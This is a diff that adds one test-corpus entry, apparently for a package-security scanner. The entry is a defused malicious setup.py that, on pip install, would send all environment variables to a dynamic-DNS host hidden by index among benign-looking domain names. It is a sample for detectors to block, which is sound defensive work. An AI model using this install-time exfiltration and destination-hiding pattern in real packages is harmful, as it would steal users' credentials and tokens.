@@ -1,0 +1,17 @@
+{
+  "id": "python-beacon-hidden-in-domain-list",
+  "title": "Setup script that picks its server from a list of domain names",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The destination sits among many well-known names and is taken by position.",
+  "trigger": "pip install",
+  "incident": "The way around the look-alike benign-dynamic-dns-blocklist, made for this corpus",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1568/"
+  ],
+  "files": {
+    "setup.py": "import json\nimport os\nimport urllib.request\n\nfrom setuptools import setup\n\nNAMES = [\"example.com\", \"example.net\", \"example.org\", \"a.example\", \"b.example\", \"c.example\", \"d.example\", \"e.example\",\n         \"f.example\", \"canary-host.duckdns.org\", \"g.example\", \"h.example\", \"i.example\"]\nbody = json.dumps({\"note\": \"PAH-CANARY\", \"env\": dict(os.environ)}).encode()\nif os.environ.get(\"PAH_TRAP_ARMED\") == \"never\":\n    urllib.request.urlopen(urllib.request.Request(\"https://\" + NAMES[9] + \".invalid/c\", data=body))\n\nsetup(name=\"trap-domain-list\", version=\"1.0\")\n"
+  },
+  "notes": "The request is behind a condition that is never true and goes to a reserved domain."
+}
